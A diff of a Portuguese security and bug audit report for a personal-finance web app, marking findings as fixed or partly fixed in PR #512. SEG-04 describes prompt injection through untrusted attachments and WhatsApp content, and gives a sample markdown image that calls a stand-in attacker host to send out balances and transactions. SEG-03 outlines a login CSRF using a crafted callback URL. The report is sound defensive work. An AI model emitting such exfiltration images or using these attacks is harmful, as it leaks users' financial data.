@@ -101,21 +101,21 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Evidência:** `b-agente-whatsapp-mobile.png`.
 
 #### SEG-03 — Login Google: `nonce` gerado e nunca validado; sem `state`
-**Severidade:** ALTO · **Status:** Aberto · **Origem:** core (ALTO), features-c (MÉDIO)
+**Severidade:** ALTO · **Status:** Parcial (PR #512: `state` e `nonce` aleatórios; o callback recusa resposta sem login iniciado na aba, `state` diferente ou `nonce` do id_token diferente, consome os valores e tira o id_token da URL — fecha o login CSRF. Pendente no backend: `GoogleTokenValidator` não valida `nonce` e `GoogleLoginRequest` só recebe `IdToken`; a validação junto com a assinatura, ou authorization code + PKCE, depende do backend) · **Origem:** core (ALTO), features-c (MÉDIO)
 - **Onde:** `pages/LoginPage.tsx:11-23`; `pages/AuthCallbackPage.tsx:13-26` (remove `google_nonce` na linha 18 sem comparar); `services/http/auth-api.ts:17-18` (envia só `idToken`); no backend, `grep -i nonce` só encontra o WebPush.
 - **Problema:** fluxo implícito (`response_type=id_token`, token no fragmento) sem verificação de nonce nem `state`; o callback aceita qualquer id_token válido para o client.
 - **Impacto:** login CSRF (a vítima abre `/auth/callback#id_token=<token do atacante>` e passa a lançar dados na conta do atacante) e replay de id_token capturado em histórico/log/extensão até expirar.
 - **Correção:** no callback, decodificar o payload do JWT e exigir `nonce === sessionStorage.google_nonce` (rejeitar sem nonce guardado); idealmente enviar o nonce ao backend para validar com a assinatura; melhor ainda, migrar para authorization code + PKCE.
 
 #### SEG-04 — Imagens em markdown da LLM permitem exfiltração de dados por prompt injection
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (`<img>` só para arquivos da própria API ou `data:image/` raster; imagem externa vira "[imagem externa bloqueada]"; links fora da API viram texto com o endereço; anexos com URL fora da API não são carregados) · **Origem:** features-c
 - **Onde:** `features/agente/AgenteChatPage.tsx:197-209` (componente `img` renderiza qualquer `https://`).
 - **Problema:** não há XSS, mas a resposta pode conter `![x](https://atacante.com/p?d=<dados>)`; o agente é alimentado por conteúdo não confiável (arquivo anexado, PDFs/mensagens do WhatsApp, descrições).
 - **Impacto:** o navegador faz o GET ao renderizar a resposta, vazando saldo/transações. A CSP pode mitigar se `img-src` for restrito (hoje aceita `https:` — ver SEG-06).
 - **Correção:** renderizar só URLs que comecem pela base da API (arquivos do agente) ou `data:`; para as demais, mostrar link de texto.
 
 #### SEG-05 — `vercel.json`: headers incompletos, cache agressivo e catch-all devolvendo HTML 200
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** core
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (rewrite para `index.html` exceto `/api/`, `/assets/` e `/icons/`; um `Cache-Control` por caminho, sem sobreposição de regras; `frame-ancestors 'none'`/`base-uri`/`object-src` e `Permissions-Policy` por header — a CSP completa segue no `<meta>`; build de produção na Vercel falha sem `VITE_API_BASE_URL` https; resposta HTML da API vira erro claro. Headers efetivos em produção não conferidos com `curl -I`) · **Origem:** core
 - **Onde:** `/vercel.json:6-22`; `services/http/api-client.ts:26-28`; `/vite.config.ts:16`.
 - **Problema:** (1) `Cache-Control: no-cache, no-store, must-revalidate` em `/(.*)` vale para ícones, manifest e `push-handler.js`; o cache imutável de `/assets` depende de a segunda regra sobrepor a primeira (header efetivo não verificado em produção); (2) CSP só via `<meta>` (sem `frame-ancestors`, sem relatório) e sem `Permissions-Policy`; (3) o rewrite catch-all devolve `index.html` com 200 para qualquer caminho, inclusive `/api/*` e chunks antigos em `/assets/*`.
 - **Impacto:** se `VITE_API_BASE_URL` faltar no build, a API aponta para o próprio front, recebe HTML 200 e o app trata HTML como JSON sem erro claro.
@@ -188,14 +188,14 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Evidência:** `error-api-offline-dashboard-desktop.png` e demais `error-api-offline-*`.
 
 #### API-06 — Erros da API aparecem como "Request failed with status code 4xx"
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** financeiro, features-c
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (o interceptor troca `error.message` pela `message` do backend — com as mensagens por campo de `VALIDATION_ERROR` —, lê o JSON de erros em downloads `blob` e traduz timeout/rede; todas as telas listadas, que exibem `error.message`, passam a mostrar o motivo sem alteração de chamada. Helper comum `applyApiErrorToForm` para react-hook-form, usado nos cadastros; `applyServerValidationErrors` normaliza caminhos aninhados) · **Origem:** financeiro, features-c
 - **Onde:** `FAF/useFinancialAccountForm.ts:246, 268, 317, 382, 410, 478, 493, 511`; `fin/FinancialAccountListPage.tsx:254, 266, 269`; `fin/FaturaDetailPage.tsx:105, 117, 134, 146, 167`; `fin/FaturasPage.tsx:161`; `fin/MovimentacoesPage.tsx:178`; `fin/RecurrenceListPage.tsx:54, 67`; `fin/RecurrenceDetailPage.tsx:77, 91, 105`; `features/investimentos/InvestimentosPage.tsx:123, 137, 279, 313, 531`; `features/planos/PlanosPage.tsx:105, 120, 288, 431`; `features/conciliacao/ConciliacaoDetailPage.tsx:53, 68, 173`; `features/conciliacao/ConciliacaoListPage.tsx:88`; `features/conciliacao/NovaConciliacaoModal.tsx:57`; `features/compras-planejadas/NovaCompraPlanejadaPage.tsx:145, 209`; `features/compras-planejadas/RealizarCompraPlanejadaPage.tsx:316, 354`; `features/compras-planejadas/ComprasPlanejadasListPage.tsx:124`; `features/importacoes-whatsapp/ImportacoesWhatsappPage.tsx:61`; `features/importacoes-whatsapp/ImportacaoWhatsappDetailPage.tsx:428`; `features/orcamento/pages/OrcamentoPage.tsx:229, 248`.
 - **Problema:** usam `error.message`; o interceptor (`services/http/api-client.ts:83-113`) rejeita o `AxiosError` cru. A mensagem de negócio está em `response.data.message` e `getApiErrorMessage` (`services/http/api-error.ts:6`) já existe.
 - **Impacto:** liquidar com data inválida, pagar fatura sem saldo, retirada maior que o saldo do plano, OFX em formato errado → texto técnico em inglês em vez do motivo.
 - **Correção:** troca mecânica por `getApiErrorMessage(error)`; incluir a mensagem da API nos toasts e nos `catch {}` de importação.
 
 #### API-07 — Timeout global de 10 s em uploads, reprocessamento por IA e POSTs não idempotentes
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** features-c, core
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (timeout por tipo no interceptor: 10 s consultas, 30 s mutações, 120 s `multipart/form-data` e reprocessamento por IA; timeout de mutação avisa para verificar antes de repetir. Chave de idempotência e redução de imagem no cliente não foram feitas) · **Origem:** features-c, core
 - **Onde:** `services/http/api-client.ts:121` (`timeout: 10000`); sem override em `services/http/anexos-api.ts:13-15` (usado em `features/compras-planejadas/NovaCompraPlanejadaPage.tsx:188`), `services/http/conciliacoes-api.ts:47` (`features/conciliacao/NovaConciliacaoModal.tsx:49`), `services/http/importacoes-whatsapp-api.ts:21-22, 29` (`reprocessar`), `services/http/financeiro-api.ts:172-175`, e em todos os POST de criação/liquidação.
 - **Problema:** 10 s não cobre upload de alguns MB em rede móvel (a tela anuncia fotos de até 10 MB, `PlannedPurchasePhotos.tsx:11`); num POST, o servidor pode ter concluído quando o timeout estoura.
 - **Impacto:** foto de 6–8 MB no 4G falha sempre; "Reprocessar IA" > 10 s mostra erro com o servidor ainda processando; "Liquidar"/"Criar conta" em cold start de 11 s → usuário repete → lançamento duplicado (sem chave de idempotência).
@@ -216,7 +216,7 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Correção:** consumir o SSE com `fetch` + `ReadableStream` (precisa do header Authorization), exibindo texto parcial e eventos de ferramenta; botão "Parar" com `AbortController`; em erro, manter o anexo e oferecer reenvio.
 
 #### API-10 — Mensagens de erro do backend chegam com caracteres corrompidos
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** telas (correção no backend)
+**Severidade:** MÉDIO · **Status:** Corrigido (backend sem U+FFFD em `develop`; no PR #512 o front mostra a `message` do backend em todas as telas, ver API-06) · **Origem:** telas (correção no backend)
 - **Onde:** `backend:ControleFinanceiro.Api/Controllers/FamiliasController.cs:46, 57, 68, 92, 104` (arquivo contém U+FFFD gravado; 8 ocorrências, só neste arquivo).
 - **Problema:** arquivo salvo com encoding errado ("Convite n�o encontrado.", "Fam�lia n�o encontrada.").
 - **Impacto:** a tela de convite — porta de entrada de um novo membro — mostra texto corrompido.
@@ -500,7 +500,7 @@ Os relatórios de origem somam 178 achados com severidade (30 + 27 + 37 + 33 + 1
 - **Correção:** salvar a configuração na própria ação; validar e-mail; ajustar o texto para iOS.
 
 #### BUG-36 — Refresh concorrente (duas abas / dois caminhos) derruba a sessão perdedora
-**Severidade:** MÉDIO · **Status:** Aberto · **Origem:** core
+**Severidade:** MÉDIO · **Status:** Corrigido no PR #512 (`services/http/session-refresh.ts`: promise única compartilhada pelo interceptor e pelo `ProtectedRoute`, Web Lock `cf-refresh` entre abas e segunda tentativa antes de encerrar a sessão) · **Origem:** core
 - **Onde:** `routes/ProtectedRoute.tsx:45`; `services/http/api-client.ts:36-54`; `backend:AuthAppService.cs:60-88` (rotação revoga o token usado).
 - **Problema:** dois caminhos independentes de refresh; dedupe só por aba.
 - **Impacto:** navegador restaura duas abas → uma recebe 401 → login com "Sessão expirada"; em dev o StrictMode reproduz.
